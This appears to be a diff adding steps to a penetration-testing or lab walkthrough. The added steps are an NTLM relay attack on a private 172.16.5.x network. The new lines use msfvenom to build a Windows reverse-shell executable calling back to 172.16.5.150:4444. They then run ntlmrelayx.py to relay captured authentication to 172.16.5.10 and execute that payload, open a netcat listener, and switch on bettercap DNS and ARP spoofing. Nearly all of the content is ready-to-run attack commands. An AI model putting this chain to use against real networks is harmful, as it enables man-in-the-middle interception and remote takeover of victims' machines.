@@ -32,3 +32,19 @@ Some client host 172.16.5.30
                            arp.spoof.targets: '172.16.5.1, 172.16.5.30'
                          arp.spoof.whitelist: ''
 ```
+
+2. msfvenom to generate the payload
+```bash
+msfvenom -a x86 -p windows/shell_reverse_tcp LHOST=172.16.5.150 LPORT=4444 -f exe -o payload.exe
+```
+3. run ntlmrelayx.py
+```bash
+ntlmrelayx.py -t 172.16.5.10 -e payload.exe
+```
+
+4. prepare listener and activate spoofing
+```bash
+nc -nlvp 4444
+dns.spoof on
+arp.spoof on
+```
